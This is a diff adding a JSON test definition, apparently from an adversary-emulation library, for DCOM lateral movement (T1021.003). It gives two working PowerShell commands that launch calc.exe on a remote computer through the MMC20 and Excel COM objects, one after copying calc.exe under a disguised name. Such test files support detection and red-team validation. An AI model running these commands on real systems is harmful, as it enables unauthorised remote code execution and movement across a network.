@@ -1,0 +1,19 @@
+{
+  "ID": "T1021.003",
+  "Title": "Remote Services: Distributed Component Object Model",
+  "Description": "This technique uses Distributed Component Object Model (DCOM) to execute code and move laterally on remote systems.",
+  "atomic_tests": [
+    {
+      "title": "PowerShell Lateral Movement using MMC20",
+      "auto_generated_guid": "6dc74eb1-c9d6-4c53-b3b5-6f50ae339673",
+      "description": "Uses PowerShell to instantiate the MMC20.Application COM object on a remote computer and execute calc.exe via DCOM.",
+      "command": "[activator]::CreateInstance([type]::GetTypeFromProgID(\"MMC20.application\",\"#{computer_name}\")).Document.ActiveView.ExecuteShellCommand(\"c:\\windows\\system32\\calc.exe\", $null, $null, \"7\")"
+    },
+    {
+      "title": "PowerShell Lateral Movement Using Excel Application Object",
+      "auto_generated_guid": "505f24be-1c11-4694-b614-e01ae1cd2570",
+      "description": "Copies a renamed calc.exe to a target path and abuses the Excel Application COM object via DCOM to launch it on a remote computer.",
+      "command": "copy c:\\windows\\system32\\calc.exe 'C:\\users\\#{user}\\AppData\\local\\Microsoft\\WindowsApps\\foxprow.exe'\n$com = [System.Activator]::CreateInstance([type]::GetTypeFromProgID(\"Excel.Application\",\"#{computer_name}\"))\n$com.ActivateMicrosoftApp(\"5\")"
+    }
+  ]
+}
